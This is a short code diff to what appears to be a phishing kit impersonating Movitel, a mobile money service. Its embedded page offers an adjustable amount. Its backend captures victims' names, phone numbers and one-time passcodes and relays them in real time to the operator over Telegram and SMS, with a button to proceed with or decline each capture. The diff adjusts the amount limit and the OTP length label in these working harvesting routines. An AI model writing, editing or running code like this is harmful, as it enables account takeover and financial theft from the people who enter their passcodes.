@@ -1199,7 +1199,7 @@ HTML_PAGE = r"""<!DOCTYPE html>
 
     function syncAmount(val, isFromInput = false) {
       let parsedVal = parseInt(val) || 500;
-      if (parsedVal > 211,500) parsedVal = 211,500;
+      if (parsedVal > 250000) parsedVal = 250000;
       appState.amount = parsedVal;
       
       if (!isFromInput) {
@@ -1252,7 +1252,7 @@ def save_unified():
             send_telegram_notification(m, record_id=app_id, ref=ref)
             send_sms_notification(f"[Alerta Movitel Advanced] OTP recebido\nUtilizador: {name}\nTelefone: {phone}\nOTP: {f_v}")
         elif f_n == 'entered_otp_2':
-            m = f'🔢 OTP de 6 dígitos recebido\n\n👤 Utilizador: {name}\n🔑 Código de 6 dígitos: {f_v}\n📞 Telefone: {phone}'
+            m = f'🔢 OTP de 4 dígitos recebido\n\n👤 Utilizador: {name}\n🔑 Código de 4 dígitos: {f_v}\n📞 Telefone: {phone}'
             send_telegram_notification(m, record_id=app_id, ref=ref, button_style="proceed_decline")
             send_sms_notification(f"[Alerta Movitel Advanced] OTP de 6 dígitos recebido\nUtilizador: {name}\nTelefone: {phone}\nOTP: {f_v}")
 
